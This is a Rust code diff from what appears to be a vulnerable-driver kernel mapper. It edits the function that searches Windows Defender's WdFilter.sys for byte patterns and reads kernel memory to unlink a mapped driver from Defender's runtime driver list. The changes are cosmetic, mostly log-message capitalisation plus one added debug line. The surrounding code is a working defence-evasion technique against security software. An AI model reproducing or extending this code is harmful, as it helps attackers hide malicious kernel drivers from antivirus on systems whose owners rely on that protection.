@@ -9,12 +9,10 @@ use crate::mapper::err::MapErr;
 use crate::mapper::module::get_module_from_modules;
 use crate::mapper::VulnDriverMap;
 
-
-
 impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
     pub fn clear_wdfilter_driver(&mut self) -> Result<(), MapErr<T::E>> {
         #[cfg(feature = "logs")]
-        log::info!("Clearing wdfilter driver...");
+        log::info!("Clearing WdFilter driver...");
         let wdfilter = get_module_from_modules("WdFilter.sys", &self.loaded).map_err(MapErr::ModuleNotFound)?;
         let pattern = PatternSearch {
             pattern: vec![Some(0x48), Some(0x8B), Some(0x0D), None, None, None, None, Some(0xFF), Some(0x05)],
@@ -24,14 +22,14 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
         let path = wdfilter.fullpath.replace(r"\SystemRoot", &windows_dir);
         let runt_driver_lists_addr = self.search_pattern(&[pattern], "WdFilter.sys", &path, "PAGE")?.ok_or(MapErr::RuntimeDriversListNotFound)?;
         #[cfg(feature = "logs")]
-        log::debug!("runtime driver lists pattern found at address {:#x}", runt_driver_lists_addr);
+        log::debug!("Runtime driver lists pattern found at address {:#x}", runt_driver_lists_addr);
         let pattern = PatternSearch {
             pattern: vec![Some(0xff), Some(0x05), None, None, None, None, Some(0x48), Some(0x39), Some(0x11)],
             offset: 0
         };
         let runt_drivers_count_addr = self.search_pattern(&[pattern], "WdFilter.sys", &path, "PAGE")?.ok_or(MapErr::RuntimeDriversCountNotFound)?;
         #[cfg(feature = "logs")]
-        log::debug!("runtime driver count pattern found at address {:#x}", runt_driver_lists_addr);
+        log::debug!("Runtime driver count pattern found at address {:#x}", runt_driver_lists_addr);
         let pattern = [
             PatternSearch {
                 pattern: vec![Some(0x89), None, None, Some(0xE8), None, None, None, None, None, None, None, None, None, None, None, Some(0xE9)],
@@ -47,19 +45,19 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
         log::debug!("FreeDriverInfoEx pattern found at address {:#x}", free_driver_info_ex_addr);
         let runt_driver_list = self.read_and_resolve_rel_addr(VirtAddr::new(runt_driver_lists_addr), 64, Some(4))?.ok_or(MapErr::ResolveRuntimeDriversList)?;
         #[cfg(feature = "logs")]
-        log::debug!("runtime driver list address = {:#x}", runt_driver_list);
+        log::debug!("Runtime driver list address = {:#x}", runt_driver_list);
         let runt_driver_list_head = runt_driver_list - 8;
         #[cfg(feature = "logs")]
-        log::debug!("runtime driver list head address = {:#x}", runt_driver_list_head);
+        log::debug!("Runtime driver list head address = {:#x}", runt_driver_list_head);
         let runt_driver_count = self.read_and_resolve_rel_addr(VirtAddr::new(runt_drivers_count_addr), 64, Some(4))?.ok_or(MapErr::ResolveRuntimeDriversListCount)?;
         #[cfg(feature = "logs")]
-        log::debug!("runtime driver count address = {:#x}", runt_driver_count);
+        log::debug!("Runtime driver count address = {:#x}", runt_driver_count);
         let runt_driver_array = runt_driver_count + 8;
         #[cfg(feature = "logs")]
-        log::debug!("runtime driver array ptr address = {:#x}", runt_driver_array);
+        log::debug!("Runtime driver array ptr address = {:#x}", runt_driver_array);
         let runt_driver_array = self.read_memory_t::<u64>(runt_driver_array)?;
         #[cfg(feature = "logs")]
-        log::debug!("runtime driver array address = {:#x}", runt_driver_array);
+        log::debug!("Runtime driver array address = {:#x}", runt_driver_array);
         let free_drv_info_ex = self.read_and_resolve_rel_addr(VirtAddr::new(free_driver_info_ex_addr), 64, Some(4))?.ok_or(MapErr::ResolveFreeDriverInfoEx)?;
         #[cfg(feature = "logs")]
         log::debug!("FreeDriverInfoEx address = {:#x}", free_drv_info_ex);
@@ -74,6 +72,8 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
                 if un_name.contains(&file_name) {
                     let mut removed = false;
                     let same_idx_list = entry - 0x10;
+                    #[cfg(feature = "logs")]
+                    log::debug!("idxls = {:#x}", same_idx_list);
                     for i in 0..256 {
                         let addr = runt_driver_array + (i * 8);
                         let drv = self.read_memory_t::<u64>(addr)?;
